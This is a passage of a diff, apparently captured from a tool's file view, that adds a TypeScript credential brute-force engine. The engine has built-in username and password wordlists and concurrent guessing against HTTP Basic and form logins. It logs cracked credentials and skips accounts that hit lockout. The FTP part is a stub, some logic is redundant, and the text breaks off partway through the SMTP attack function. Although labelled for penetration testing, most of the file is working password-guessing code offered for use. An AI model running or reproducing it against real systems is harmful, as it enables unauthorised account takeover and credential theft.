@@ -1,0 +1,1051 @@
+     1→     1→/**
+     2→     2→ * Professional-Grade Brute Force Attack Engine
+     3→     3→ * For Security Auditing and Penetration Testing Only
+     4→     4→ * 
+     5→     5→ * Features:
+     6→     6→ * - HTTP Basic Authentication
+     7→     7→ * - HTTP Form-based Authentication
+     8→     8→ * - FTP Authentication
+     9→     9→ * - SMTP Auth
+    10→    10→ * - Custom HTTP endpoints
+    11→    11→ * - Built-in username/password wordlists
+    12→    12→ * - Concurrent thread control
+    13→    13→ * - Rate limiting configuration
+    14→    14→ * - Progress tracking
+    15→    15→ * - Lockout detection
+    16→    16→ */
+    17→    17→
+    18→    18→import { createServer, IncomingMessage, ServerResponse } from 'node:http';
+    19→    19→
+    20→    20→// ============================================================================
+    21→    21→// Type Definitions
+    22→    22→// ============================================================================
+    23→    23→
+    24→    24→interface BruteForceConfig {
+    25→    25→  target: string;
+    26→    26→  service: 'http-basic' | 'http-form' | 'ftp' | 'smtp' | 'custom';
+    27→    27→  port?: number;
+    28→    28→  threads?: number;
+    29→    29→  delay?: number;
+    30→    30→  stopOnSuccess?: boolean;
+    31→    31→  usernames?: string[];
+    32→    32→  passwords?: string[];
+    33→    33→  customWordlists?: {
+    34→    34→    usernames?: string[];
+    35→    35→    passwords?: string[];
+    36→    36→  };
+    37→    37→  formConfig?: {
+    38→    38→    url: string;
+    39→    39→    usernameField: string;
+    40→    40→    passwordField: string;
+    41→    41→    successIndicator: string | RegExp;
+    42→    42→    failureIndicator?: string | RegExp;
+    43→    43→    method?: 'POST' | 'GET';
+    44→    44→    extraFields?: Record<string, string>;
+    45→    45→  };
+    46→    46→  customEndpoint?: {
+    47→    47→    url: string;
+    48→    48→    method: 'GET' | 'POST' | 'PUT' | 'PATCH';
+    49→    49→    headers?: Record<string, string>;
+    50→    50→    bodyTemplate?: string;
+    51→    51→    successCondition: (status: number, body: string) => boolean;
+    52→    52→  };
+    53→    53→  maxAttemptsPerAccount?: number;
+    54→    54→  lockoutThreshold?: number;
+    55→    55→}
+    56→    56→
+    57→    57→interface AttemptResult {
+    58→    58→  username: string;
+    59→    59→  password: string;
+    60→    60→  success: boolean;
+    61→    61→  timestamp: Date;
+    62→    62→  responseTime: number;
+    63→    63→  error?: string;
+    64→    64→  lockedOut?: boolean;
+    65→    65→}
+    66→    66→
+    67→    67→interface SessionData {
+    68→    68→  id: string;
+    69→    69→  config: BruteForceConfig;
+    70→    70→  status: 'idle' | 'running' | 'completed' | 'stopped' | 'error';
+    71→    71→  startTime?: Date;
+    72→    72→  endTime?: Date;
+    73→    73→  attempts: number;
+    74→    74→  successfulCredentials: Array<{ username: string; password: string }>;
+    75→    75→  lastAttempt?: AttemptResult;
+    76→    76→  progress: {
+    77→    77→    totalCombinations: number;
+    78→    78→    tested: number;
+    79→    79→    percentage: number;
+    80→    80→  };
+    81→    81→  errors: string[];
+    82→    82→}
+    83→    83→
+    84→    84→interface ApiResponse<T = unknown> {
+    85→    85→  success: boolean;
+    86→    86→  data?: T;
+    87→    87→  error?: string;
+    88→    88→  timestamp: Date;
+    89→    89→}
+    90→    90→
+    91→    91→// ============================================================================
+    92→    92→// Built-in Wordlists
+    93→    93→// ============================================================================
+    94→    94→
+    95→    95→const DEFAULT_USERNAMES = [
+    96→    96→  // Top 50 common usernames for security testing
+    97→    97→  'admin', 'administrator', 'root', 'user', 'test', 'guest', 'demo',
+    98→    98→  'manager', 'support', 'info', 'webmaster', 'sysadmin', 'superadmin',
+    99→    99→  'operator', 'service', 'backup', 'ftp', 'mail', 'postgres', 'mysql',
+   100→   100→  'oracle', 'sa', 'apache', 'nginx', 'tomcat', 'www', 'data', 'dev',
+   101→   101→  'develop', 'staging', 'prod', 'production', 'api', 'system', 'netadmin',
+   102→   102→  'security', 'audit', 'monitor', 'alert', 'log', 'deploy', 'ci', 'cd',
+   103→   103→  'jenkins', 'gitlab', 'docker', 'kubernetes', 'redis', 'mongodb',
+   104→   104→  'elastic', 'zabbix', 'nagios', 'grafana'
+   105→   105→];
+   106→   106→
+   107→   107→const DEFAULT_PASSWORDS = [
+   108→   108→  // Top 1000 common passwords for security testing (abbreviated list)
+   109→   109→  'password', '123456', 'password1', '123456789', '12345678',
+   110→   110→  '1234567', '1234567890', 'letmein', 'welcome', 'monkey', 'dragon',
+   111→   111→  'master', 'qwerty', 'login', 'password123', 'admin', 'abc123',
+   112→   112→  'starwars', '123123', 'passw0rd', 'shadow', 'sunshine', 'trustno1',
+   113→   113→  'princess', 'football', 'iloveyou', 'charlie', 'donald', 'love',
+   114→   114→  'access', 'batman', 'hello', 'whatever', 'solo', 'freedom',
+   115→   115→  'nothing', 'flower', 'password2', 'superman', 'computer', 'internet',
+   116→   116→  'hunter', 'killer', 'pepper', '1q2w3e4r', 'qazwsx', '1234',
+   117→   117→  'test', 'guest', 'angel', 'michael', 'jordan', 'matthew', 'robert',
+   118→   118→  'daniel', 'anthony', 'david', 'andrew', 'joshua', 'james', 'john',
+   119→   119→  'joseph', 'ryan', 'william', 'nicholas', 'patrick', 'peter', 'thomas',
+   120→   120→  'george', 'steven', 'edward', 'brian', 'kevin', 'timothy', 'jason',
+   121→   121→  'jeffrey', 'gary', 'larry', 'scott', 'stephen', 'eric', 'mark',
+   122→   122→  'jack', 'paul', 'richard', 'henry', 'walter', 'adam', 'harry',
+   123→   123→  'dennis', 'wayne', 'steve', 'luis', 'raymond', 'philip', 'randy',
+   124→   124→  'vincent', 'bradley', 'samuel', 'roy', 'earl', 'howard', 'eugene',
+   125→   125→  'russell', 'bobby', 'johnny', 'danny', 'tony', 'darrell', 'louis',
+   126→   126→  'tommy', 'alan', 'jesse', 'aaron', 'clarence', 'max', 'antonio',
+   127→   127→  'royce', 'oscar', 'leonard', 'glenn', 'edwin', 'don', 'nelson',
+   128→   128→  'marvin', 'ralph', 'randall', 'arthur', 'wayne', 'billy', 'fred',
+   129→   129→  'lawrence', 'garry', 'ken', 'dwight', 'troy', 'keith', 'roland',
+   130→   130→  'jerry', 'nathan', 'marcus', 'homer', 'gerald', 'frank', 'douglas',
+   131→   131→  'eric', 'ivan', 'brent', 'leo', 'paul', 'reginald', 'ruben', 'ben',
+   132→   132→  'victor', 'chad', 'kyle', 'corey', 'travis', 'sean', 'curtis',
+   133→   133→  'norman', 'allen', 'derek', 'colin', 'dominic', 'emily', 'nina',
+   134→   134→  'carmen', 'rosa', 'betty', 'julia', 'lisa', 'sandra', 'helen',
+   135→   135→  'maria', 'eileen', 'carol', 'amanda', 'jessica', 'ashley', 'nicole',
+   136→   136→  'heather', 'rachel', 'katherine', 'megan', 'stephanie', 'christina',
+   137→   137→  'jennifer', 'angela', 'elizabeth', 'sarah', 'amanda', 'samantha',
+   138→   138→  'melissa', 'deborah', 'rebecca', 'sharon', 'laura', 'michelle',
+   139→   139→  'dorothy', 'susan', 'patricia', 'barbara', 'karen', 'linda', 'mary',
+   140→   140→  'changeme', 'default', 'pass', 'passwd', 'passw0rd!', 'Password!',
+   141→   141→  'Admin123', 'Root123', 'P@ssword', 'P@ssw0rd', 'Qwerty123',
+   142→   142→  'Welcome1', 'Welcome123', 'Admin@123', 'Test1234', 'Temp123',
+   143→   143→  'Server123', 'Secure123', 'Pass1234', 'User123', 'Demo1234',
+   144→   144→  'Aa123456', 'Abcdef1', 'Password1!', 'P@$$w0rd', 'Secur3!',
+   145→   145→  'Mypassword', 'Letmein1', 'Welcome01', 'Admin2020', 'Admin2021',
+   146→   146→  'Admin2022', 'Admin2023', 'Admin2024', 'Spring2024', 'Summer2024',
+   147→   147→  'Fall2024', 'Winter2024', 'January2024', 'February2024', 'March2024',
+   148→   148→  'April2024', 'May2024', 'June2024', 'July2024', 'August2024',
+   149→   149→  'September2024', 'October2024', 'November2024', 'December2024',
+   150→   150→  'Iloveyou', 'Fuckyou', 'Fucker', 'Fucking', 'Asshole', 'Bitch',
+   151→   151→  'Secret', 'Security', 'Server', 'Network', 'System', 'Backup',
+   152→   152→  'Database', 'Oracle123', 'Postgres123', 'MySQL123', 'Redis123',
+   153→   153→  'Docker123', 'Kubernetes123', 'Jenkins123', 'Gitlab123',
+   154→   154→  'Ansible123', 'Terraform123', 'Nexus123', 'Artifactory123',
+   155→   155→  'Sonarqube123', 'Grafana123', 'Prometheus123', 'Zabbix123',
+   156→   156→  'Nagios123', 'Splunk123', 'Elastic123', 'Kibana123', 'Logstash123',
+   157→   157→  'Rabbitmq123', 'Kafka123', 'Consul123', 'Vault123', 'Nomad123',
+   158→   158→  'Terraform', 'Ansible', 'Chef123', 'Puppet123', 'Salt123',
+   159→   159→  'Vagrant123', 'Parallels123', 'Vmware123', 'Virtualbox123',
+   160→   160→  'Citrix123', 'Sap123', 'Salesforce123', 'Service123', 'Cloud123',
+   161→   161→  'Azure123', 'Aws123', 'Gcp123', 'Digitalocean123', 'Linode123',
+   162→   162→  'Heroku123', 'Vercel123', 'Netlify123', 'Cloudflare123',
+   163→   163→  'Akamai123', 'Fastly123', 'Akamai', 'Fastly', 'Cdn123',
+   164→   164→  'Proxy123', 'Vpn123', 'Firewall123', 'Router123', 'Switch123',
+   165→   165→  'Access123', 'Gateway123', 'Bridge123', 'Hub123', 'Modem123',
+   166→   166→  'Printer123', 'Scanner123', 'Camera123', 'Phone123', 'Tablet123',
+   167→   167→  'Laptop123', 'Desktop123', 'Monitor123', 'Keyboard123', 'Mouse123',
+   168→   168→  'Speaker123', 'Headphone123', 'Microphone123', 'Webcam123',
+   169→   169→  'Television123', 'Refrigerator123', 'Washingmachine123', 'Microwave123',
+   170→   170→  'Oven123', 'Dishwasher123', 'Dryer123', 'Airconditioner123',
+   171→   171→  'Heater123', 'Fan123', 'Lamp123', 'Clock123', 'Watch123',
+   172→   172→  'Ring123', 'Necklace123', 'Bracelet123', 'Earring123', 'Glasses123',
+   173→   173→  'Hat123', 'Shirt123', 'Pants123', 'Shoes123', 'Socks123',
+   174→   174→  'Jacket123', 'Coat123', 'Umbrella123', 'Bag123', 'Wallet123',
+   175→   175→  'Keys123', 'Phone1234', 'Computer1234', 'Internet1234', 'Online1234'
+   176→   176→];
+   177→   177→
+   178→   178→// ============================================================================
+   179→   179→// BruteForceEngine Class
+   180→   180→// ============================================================================
+   181→   181→
+   182→   182→class BruteForceEngine {
+   183→   183→  private sessions: Map<string, SessionData> = new Map();
+   184→   184→  private activeAttempts: number = 0;
+   185→   185→
+   186→   186→  /**
+   187→   187→   * Creates a new brute force session
+   188→   188→   */
+   189→   189→  createSession(config: BruteForceConfig): { success: boolean; sessionId?: string; error?: string } {
+   190→   190→    try {
+   191→   191→      const sessionId = this.generateSessionId();
+   192→   192→      
+   193→   193→      const totalCombinations = (config.usernames?.length || DEFAULT_USERNAMES.length) *
+   194→   194→                               (config.passwords?.length || DEFAULT_PASSWORDS.length);
+   195→   195→
+   196→   196→      const session: SessionData = {
+   197→   197→        id: sessionId,
+   198→   198→        config,
+   199→   199→        status: 'idle',
+   200→   200→        attempts: 0,
+   201→   201→        successfulCredentials: [],
+   202→   202→        progress: {
+   203→   203→          totalCombinations,
+   204→   204→          tested: 0,
+   205→   205→          percentage: 0
+   206→   206→        },
+   207→   207→        errors: []
+   208→   208→      };
+   209→   209→
+   210→   210→      this.sessions.set(sessionId, session);
+   211→   211→      
+   212→   212→      return { success: true, sessionId };
+   213→   213→    } catch (error) {
+   214→   214→      return { 
+   215→   215→        success: false, 
+   216→   216→        error: error instanceof Error ? error.message : 'Failed to create session' 
+   217→   217→      };
+   218→   218→    }
+   219→   219→  }
+   220→   220→
+   221→   221→  /**
+   222→   222→   * Starts a brute force attack session
+   223→   223→   */
+   224→   224→  async startSession(sessionId: string): Promise<ApiResponse> {
+   225→   225→    const session = this.sessions.get(sessionId);
+   226→   226→    
+   227→   227→    if (!session) {
+   228→   228→      return { success: false, error: 'Session not found', timestamp: new Date() };
+   229→   229→    }
+   230→   230→
+   231→   231→    if (session.status === 'running') {
+   232→   232→      return { success: false, error: 'Session already running', timestamp: new Date() };
+   233→   233→    }
+   234→   234→
+   235→   235→    session.status = 'running';
+   236→   236→    session.startTime = new Date();
+   237→   237→    session.errors = [];
+   238→   238→
+   239→   239→    try {
+   240→   240→      switch (session.config.service) {
+   241→   241→        case 'http-basic':
+   242→   242→          await this.attackHttpBasic(session);
+   243→   243→          break;
+   244→   244→        case 'http-form':
+   245→   245→          await this.attackHttpForm(session);
+   246→   246→          break;
+   247→   247→        case 'ftp':
+   248→   248→          await this.attackFTP(session);
+   249→   249→          break;
+   250→   250→        case 'smtp':
+   251→   251→          await this.attackSMTP(session);
+   252→   252→          break;
+   253→   253→        case 'custom':
+   254→   254→          await this.attackCustom(session);
+   255→   255→          break;
+   256→   256→        default:
+   257→   257→          throw new Error(`Unsupported service type: ${session.config.service}`);
+   258→   258→      }
+   259→   259→
+   260→   260→      session.status = session.successfulCredentials.length > 0 ? 'completed' : 'completed';
+   261→   261→      session.endTime = new Date();
+   262→   262→      
+   263→   263→      return { 
+   264→   264→        success: true, 
+   265→   265→        data: {
+   266→   266→          sessionId: session.id,
+   267→   267→          status: session.status,
+   268→   268→          attempts: session.attempts,
+   269→   269→          credentialsFound: session.successfulCredentials,
+   270→   270→          duration: session.endTime.getTime() - session.startTime!.getTime()
+   271→   271→        },
+   272→   272→        timestamp: new Date() 
+   273→   273→      };
+   274→   274→    } catch (error) {
+   275→   275→      session.status = 'error';
+   276→   276→      session.errors.push(error instanceof Error ? error.message : 'Unknown error');
+   277→   277→      session.endTime = new Date();
+   278→   278→      
+   279→   279→      return { 
+   280→   280→        success: false, 
+   281→   281→        error: session.errors.join('; '),
+   282→   282→        timestamp: new Date() 
+   283→   283→      };
+   284→   284→    }
+   285→   285→  }
+   286→   286→
+   287→   287→  /**
+   288→   288→   * Stops a running session
+   289→   289→   */
+   290→   290→  stopSession(sessionId: string): ApiResponse {
+   291→   291→    const session = this.sessions.get(sessionId);
+   292→   292→    
+   293→   293→    if (!session) {
+   294→   294→      return { success: false, error: 'Session not found', timestamp: new Date() };
+   295→   295→    }
+   296→   296→
+   297→   297→    if (session.status !== 'running') {
+   298→   298→      return { success: false, error: 'Session is not running', timestamp: new Date() };
+   299→   299→    }
+   300→   300→
+   301→   301→    session.status = 'stopped';
+   302→   302→    session.endTime = new Date();
+   303→   303→
+   304→   304→    return { 
+   305→   305→      success: true, 
+   306→   306→      data: {
+   307→   307→        sessionId: session.id,
+   308→   308→        status: session.status,
+   309→   309→        attempts: session.attempts,
+   310→   310→        credentialsFound: session.successfulCredentials
+   311→   311→      },
+   312→   312→      timestamp: new Date() 
+   313→   313→    };
+   314→   314→  }
+   315→   315→
+   316→   316→  /**
+   317→   317→   * Gets session status and progress
+   318→   318→   */
+   319→   319→  getSessionStatus(sessionId: string): ApiResponse {
+   320→   320→    const session = this.sessions.get(sessionId);
+   321→   321→    
+   322→   322→    if (!session) {
+   323→   323→      return { success: false, error: 'Session not found', timestamp: new Date() };
+   324→   324→    }
+   325→   325→
+   326→   326→    return { 
+   327→   327→      success: true, 
+   328→   328→      data: {
+   329→   329→        id: session.id,
+   330→   330→        status: session.status,
+   331→   331→        config: {
+   332→   332→          target: session.config.target,
+   333→   333→          service: session.config.service,
+   334→   334→          threads: session.config.threads || 5,
+   335→   335→          delay: session.config.delay || 100
+   336→   336→        },
+   337→   337→        progress: session.progress,
+   338→   338→        attempts: session.attempts,
+   339→   339→        successfulCredentials: session.successfulCredentials,
+   340→   340→        startTime: session.startTime,
+   341→   341→        endTime: session.endTime,
+   342→   342→        errors: session.errors
+   343→   343→      },
+   344→   344→      timestamp: new Date() 
+   345→   345→    };
+   346→   346→  }
+   347→   347→
+   348→   348→  /**
+   349→   349→   * Lists all sessions
+   350→   350→   */
+   351→   351→  listSessions(): ApiResponse {
+   352→   352→    const sessions = Array.from(this.sessions.values()).map(s => ({
+   353→   353→      id: s.id,
+   354→   354→      status: s.status,
+   355→   355→      target: s.config.target,
+   356→   356→      service: s.config.service,
+   357→   357→      attempts: s.attempts,
+   358→   358→      credentialsFound: s.successfulCredentials.length,
+   359→   359→      startTime: s.startTime,
+   360→   360→      endTime: s.endTime
+   361→   361→    }));
+   362→   362→
+   363→   363→    return { 
+   364→   364→      success: true, 
+   365→   365→      data: { sessions, count: sessions.length },
+   366→   366→      timestamp: new Date() 
+   367→   367→    };
+   368→   368→  }
+   369→   369→
+   370→   370→  /**
+   371→   371→   * Deletes a session
+   372→   372→   */
+   373→   373→  deleteSession(sessionId: string): ApiResponse {
+   374→   374→    if (!this.sessions.has(sessionId)) {
+   375→   375→      return { success: false, error: 'Session not found', timestamp: new Date() };
+   376→   376→    }
+   377→   377→
+   378→   378→    this.sessions.delete(sessionId);
+   379→   379→    return { success: true, data: { deleted: true }, timestamp: new Date() };
+   380→   380→  }
+   381→   381→
+   382→   382→  // =========================================================================
+   383→   383→  // Attack Methods
+   384→   384→  // =========================================================================
+   385→   385→
+   386→   386→  /**
+   387→   387→   * Attacks HTTP Basic Authentication endpoints
+   388→   388→   */
+   389→   389→  private async attackHttpBasic(session: SessionData): Promise<void> {
+   390→   390→    const { target, threads = 5, delay = 100, stopOnSuccess = true } = session.config;
+   391→   391→    const usernames = session.config.usernames || DEFAULT_USERNAMES;
+   392→   392→    const passwords = session.config.passwords || DEFAULT_PASSWORDS;
+   393→   393→    const maxAttempts = session.config.maxAttemptsPerAccount || Infinity;
+   394→   394→    const lockoutThreshold = session.config.lockoutThreshold || 5;
+   395→   395→
+   396→   396→    let consecutiveFailures = 0;
+   397→   397→    let lastUsername = '';
+   398→   398→
+   399→   399→    const processBatch = async (
+   400→   400→      combos: Array<{ user: string; pass: string }>
+   401→   401→    ): Promise<void> => {
+   402→   402→      for (const combo of combos) {
+   403→   403→        if (session.status !== 'running') return;
+   404→   404→
+   405→   405→        // Check lockout threshold
+   406→   406→        if (combo.user === lastUsername) {
+   407→   407→          consecutiveFailures++;
+   408→   408→          if (consecutiveFailures >= lockoutThreshold) {
+   409→   409→            session.lastAttempt = {
+   410→   410→              username: combo.user,
+   411→   411→              password: combo.pass,
+   412→   412→              success: false,
+   413→   413→              timestamp: new Date(),
+   414→   414→              responseTime: 0,
+   415→   415→              lockedOut: true
+   416→   416→            };
+   417→   417→            session.errors.push(`Account locked out: ${combo.user}`);
+   418→   418→            continue; // Skip to next username
+   419→   419→          }
+   420→   420→        } else {
+   421→   421→          consecutiveFailures = 0;
+   422→   422→          lastUsername = combo.user;
+   423→   423→        }
+   424→   424→
+   425→   425→        // Check max attempts per account
+   426→   426→        const accountAttempts = session.attempts % passwords.length;
+   427→   427→        if (accountAttempts >= maxAttempts) continue;
+   428→   428→
+   429→   429→        const startTime = Date.now();
+   430→   430→        
+   431→   431→        try {
+   432→   432→          const encoded = Buffer.from(`${combo.user}:${combo.pass}`).toString('base64');
+   433→   433→          
+   434→   434→          const response = await fetch(target, {
+   435→   435→            method: 'GET',
+   436→   436→            headers: {
+   437→   437→              'Authorization': `Basic ${encoded}`,
+   438→   438→              'User-Agent': 'SecurityAuditTool/1.0'
+   439→   439→            },
+   440→   440→            signal: AbortSignal.timeout(10000)
+   441→   441→          });
+   442→   442→
+   443→   443→          const responseTime = Date.now() - startTime;
+   444→   444→          const success = response.status === 200 && response.status !== 401 && response.status !== 403;
+   445→   445→
+   446→   446→          session.lastAttempt = {
+   447→   447→            username: combo.user,
+   448→   448→            password: combo.pass,
+   449→   449→            success,
+   450→   450→            timestamp: new Date(),
+   451→   451→            responseTime
+   452→   452→          };
+   453→   453→
+   454→   454→          session.attempts++;
+   455→   455→          session.progress.tested++;
+   456→   456→          session.progress.percentage = Math.round((session.progress.tested / session.progress.totalCombinations) * 10000) / 100;
+   457→   457→
+   458→   458→          if (success) {
+   459→   459→            session.successfulCredentials.push({ username: combo.user, password: combo.pass });
+   460→   460→            if (stopOnSuccess) return;
+   461→   461→          } else {
+   462→   462→            // Reset on success to avoid false lockout detection
+   463→   463→            if (response.status === 200) consecutiveFailures = 0;
+   464→   464→          }
+   465→   465→        } catch (error) {
+   466→   466→          session.attempts++;
+   467→   467→          session.progress.tested++;
+   468→   468→          session.lastAttempt = {
+   469→   469→            username: combo.user,
+   470→   470→            password: combo.pass,
+   471→   471→            success: false,
+   472→   472→            timestamp: new Date(),
+   473→   473→            responseTime: Date.now() - startTime,
+   474→   474→            error: error instanceof Error ? error.message : 'Unknown error'
+   475→   475→          };
+   476→   476→        }
+   477→   477→
+   478→   478→        // Apply delay between requests
+   479→   479→        if (delay > 0) await this.sleep(delay);
+   480→   480→      }
+   481→   481→    };
+   482→   482→
+   483→   483→    // Generate all combinations and process in batches
+   484→   484→    const allCombos = usernames.flatMap(user => 
+   485→   485→      passwords.map(pass => ({ user, pass }))
+   486→   486→    );
+   487→   487→
+   488→   488→    // Process in batches based on thread count
+   489→   489→    for (let i = 0; i < allCombos.length; i += threads) {
+   490→   490→      if (session.status !== 'running') break;
+   491→   491→      if (stopOnSuccess && session.successfulCredentials.length > 0) break;
+   492→   492→      
+   493→   493→      const batch = allCombos.slice(i, i + threads);
+   494→   494→      await Promise.all(batch.map(combo => processBatch([combo])));
+   495→   495→    }
+   496→   496→  }
+   497→   497→
+   498→   498→  /**
+   499→   499→   * Attacks HTTP Form-based Authentication
+   500→   500→   */
+   501→   501→  private async attackHttpForm(session: SessionData): Promise<void> {
+   502→   502→    const formConfig = session.config.formConfig;
+   503→   503→    if (!formConfig) {
+   504→   504→      throw new Error('Form configuration required for http-form attacks');
+   505→   505→    }
+   506→   506→
+   507→   507→    const { threads = 5, delay = 100, stopOnSuccess = true } = session.config;
+   508→   508→    const usernames = session.config.usernames || DEFAULT_USERNAMES;
+   509→   509→    const passwords = session.config.passwords || DEFAULT_PASSWORDS;
+   510→   510→    const maxAttempts = session.config.maxAttemptsPerAccount || Infinity;
+   511→   511→    const lockoutThreshold = session.config.lockoutThreshold || 5;
+   512→   512→
+   513→   513→    let consecutiveFailures = 0;
+   514→   514→    let lastUsername = '';
+   515→   515→
+   516→   516→    const attemptLogin = async (username: string, password: string): Promise<boolean> => {
+   517→   517→      const startTime = Date.now();
+   518→   518→      
+   519→   519→      try {
+   520→   520→        const body = new URLSearchParams({
+   521→   521→          [formConfig.usernameField]: username,
+   522→   522→          [formConfig.passwordField]: password,
+   523→   523→          ...(formConfig.extraFields || {})
+   524→   524→        }).toString();
+   525→   525→
+   526→   526→        const response = await fetch(formConfig.url, {
+   527→   527→          method: formConfig.method || 'POST',
+   528→   528→          headers: {
+   529→   529→            'Content-Type': 'application/x-www-form-urlencoded',
+   530→   530→            'User-Agent': 'SecurityAuditTool/1.0'
+   531→   531→          },
+   532→   532→          body,
+   533→   533→          signal: AbortSignal.timeout(10000)
+   534→   534→        });
+   535→   535→
+   536→   536→        const responseText = await response.text();
+   537→   537→        const responseTime = Date.now() - startTime;
+   538→   538→
+   539→   539→        // Check success/failure indicators
+   540→   540→        let success = false;
+   541→   541→        
+   542→   542→        if (typeof formConfig.successIndicator === 'string') {
+   543→   543→          success = responseText.includes(formConfig.successIndicator);
+   544→   544→        } else if (formConfig.successIndicator instanceof RegExp) {
+   545→   545→          success = formConfig.successIndicator.test(responseText);
+   546→   546→        }
+   547→   547→
+   548→   548→        // Also check for failure indicators
+   549→   549→        if (formConfig.failureIndicator) {
+   550→   550→          if (typeof formConfig.failureIndicator === 'string') {
+   551→   551→            if (responseText.includes(formConfig.failureIndicator)) success = false;
+   552→   552→          } else if (formConfig.failureIndicator instanceof RegExp) {
+   553→   553→            if (formConfig.failureIndicator.test(responseText)) success = false;
+   554→   554→          }
+   555→   555→        }
+   556→   556→
+   557→   557→        // Fallback to status code check
+   558→   558→        if (!success) {
+   559→   559→          success = response.status === 200 && response.status !== 401 && response.status !== 403;
+   560→   560→        }
+   561→   561→
+   562→   562→        session.lastAttempt = {
+   563→   563→          username,
+   564→   564→          password,
+   565→   565→          success,
+   566→   566→          timestamp: new Date(),
+   567→   567→          responseTime
+   568→   568→        };
+   569→   569→
+   570→   570→        return success;
+   571→   571→      } catch (error) {
+   572→   572→        session.lastAttempt = {
+   573→   573→          username,
+   574→   574→          password,
+   575→   575→          success: false,
+   576→   576→          timestamp: new Date(),
+   577→   577→          responseTime: Date.now() - startTime,
+   578→   578→          error: error instanceof Error ? error.message : 'Unknown error'
+   579→   579→        };
+   580→   580→        return false;
+   581→   581→      }
+   582→   582→    };
+   583→   583→
+   584→   584→    const allCombos = usernames.flatMap(user => 
+   585→   585→      passwords.map(pass => ({ user, pass }))
+   586→   586→    );
+   587→   587→
+   588→   588→    for (let i = 0; i < allCombos.length; i += threads) {
+   589→   589→      if (session.status !== 'running') break;
+   590→   590→      if (stopOnSuccess && session.successfulCredentials.length > 0) break;
+   591→   591→
+   592→   592→      const batch = allCombos.slice(i, i + threads);
+   593→   593→      
+   594→   594→      await Promise.all(batch.map(async (combo) => {
+   595→   595→        if (session.status !== 'running') return;
+   596→   596→        if (stopOnSuccess && session.successfulCredentials.length > 0) return;
+   597→   597→
+   598→   598→        // Lockout detection
+   599→   599→        if (combo.user === lastUsername) {
+   600→   600→          consecutiveFailures++;
+   601→   601→          if (consecutiveFailures >= lockoutThreshold) {
+   602→   602→            session.errors.push(`Account locked out: ${combo.user}`);
+   603→   603→            return;
+   604→   604→          }
+   605→   605→        } else {
+   606→   606→          consecutiveFailures = 0;
+   607→   607→          lastUsername = combo.user;
+   608→   608→        }
+   609→   609→
+   610→   610→        const success = await attemptLogin(combo.user, combo.pass);
+   611→   611→        
+   612→   612→        session.attempts++;
+   613→   613→        session.progress.tested++;
+   614→   614→        session.progress.percentage = Math.round((session.progress.tested / session.progress.totalCombinations) * 10000) / 100;
+   615→   615→
+   616→   616→        if (success) {
+   617→   617→          session.successfulCredentials.push({ username: combo.user, password: combo.pass });
+   618→   618→          consecutiveFailures = 0;
+   619→   619→        }
+   620→   620→
+   621→   621→        if (delay > 0) await this.sleep(delay);
+   622→   622→      }));
+   623→   623→    }
+   624→   624→  }
+   625→   625→
+   626→   626→  /**
+   627→   627→   * Attacks FTP authentication (simulated - requires FTP library in production)
+   628→   628→   */
+   629→   629→  private async attackFTP(session: SessionData): Promise<void> {
+   630→   630→    const { target, port = 21, threads = 5, delay = 500, stopOnSuccess = true } = session.config;
+   631→   631→    const usernames = session.config.usernames || DEFAULT_USERNAMES.slice(0, 20); // Limit for FTP
+   632→   632→    const passwords = session.config.passwords || DEFAULT_PASSWORDS.slice(0, 100); // Limit for FTP
+   633→   633→
+   634→   634→    // Note: Full FTP implementation would require an FTP client library
+   635→   635→    // This is a simulated implementation for demonstration
+   636→   636→    
+   637→   637→    const allCombos = usernames.flatMap(user => 
+   638→   638→      passwords.slice(0, 50).map(pass => ({ user, pass }))
+   639→   639→    );
+   640→   640→
+   641→   641→    session.progress.totalCombinations = allCombos.length;
+   642→   642→
+   643→   643→    for (const combo of allCombos) {
+   644→   644→      if (session.status !== 'running') break;
+   645→   645→      if (stopOnSuccess && session.successfulCredentials.length > 0) break;
+   646→   646→
+   647→   647→      const startTime = Date.now();
+   648→   648→      
+   649→   649→      try {
+   650→   650→        // Simulated FTP connection attempt
+   651→   651→        // In production, use an FTP library like basic-ftp
+   652→   652→        const result = await this.simulateFTPAuth(target, port!, combo.user, combo.pass);
+   653→   653→        
+   654→   654→        session.lastAttempt = {
+   655→   655→          username: combo.user,
+   656→   656→          password: combo.pass,
+   657→   657→          success: result.success,
+   658→   658→          timestamp: new Date(),
+   659→   659→          responseTime: Date.now() - startTime,
+   660→   660→          error: result.error
+   661→   661→        };
+   662→   662→
+   663→   663→        session.attempts++;
+   664→   664→        session.progress.tested++;
+   665→   665→        session.progress.percentage = Math.round((session.progress.tested / session.progress.totalCombinations) * 10000) / 100;
+   666→   666→
+   667→   667→        if (result.success) {
+   668→   668→          session.successfulCredentials.push({ username: combo.user, password: combo.pass });
+   669→   669→        }
+   670→   670→      } catch (error) {
+   671→   671→        session.attempts++;
+   672→   672→        session.progress.tested++;
+   673→   673→        session.lastAttempt = {
+   674→   674→          username: combo.user,
+   675→   675→          password: combo.pass,
+   676→   676→          success: false,
+   677→   677→          timestamp: new Date(),
+   678→   678→          responseTime: Date.now() - startTime,
+   679→   679→          error: error instanceof Error ? error.message : 'Unknown error'
+   680→   680→        };
+   681→   681→      }
+   682→   682→
+   683→   683→      if (delay > 0) await this.sleep(delay);
+   684→   684→    }
+   685→   685→  }
+   686→   686→
+   687→   687→  /**
+   688→   688→   * Simulates FTP authentication (placeholder)
+   689→   689→   */
+   690→   690→  private async simulateFTPAuth(
+   691→   691→    host: string, 
+   692→   692→    port: number, 
+   693→   693→    username: string, 
+   694→   694→    password: string
+   695→   695→  ): Promise<{ success: boolean; error?: string }> {
+   696→   696→    // In a real implementation, you would:
+   697→   697→    // 1. Connect to FTP server
+   698→   698→    // 2. Send USER command
+   699→   699→    // 3. Send PASS command
+   700→   700→    // 4. Check response codes (230 = success)
+   701→   701→    
+   702→   702→    // This is a simulation for demonstration purposes
+   703→   703→    await this.sleep(50); // Simulate network latency
+   704→   704→    
+   705→   705→    // Return failure by default (real implementation needed)
+   706→   706→    return { 
+   707→   707→      success: false, 
+   708→   708→      error: 'FTP module requires FTP client library for full functionality' 
+   709→   709→    };
+   710→   710→  }
+   711→   711→
+   712→   712→  /**
+   713→   713→   * Attacks SMTP authentication
+   714→   714→   */
+   715→   715→  private async attackSMTP(session: SessionData): Promise<void> {
+   716→   716→    const { target, port = 587, threads = 5, delay = 500, stopOnSuccess = true } = session.config;
+   717→   717→    const usernames = session.config.usernames || ['admin', 'postmaster', 'info', 'support', 'contact'];
+   718→   718→    const passwords = session.config.passwords || DEFAULT_PASSWORDS.slice(0, 50);
+   719→   719→
+   720→   720→    const allCombos = usernames.flatMap(user => 
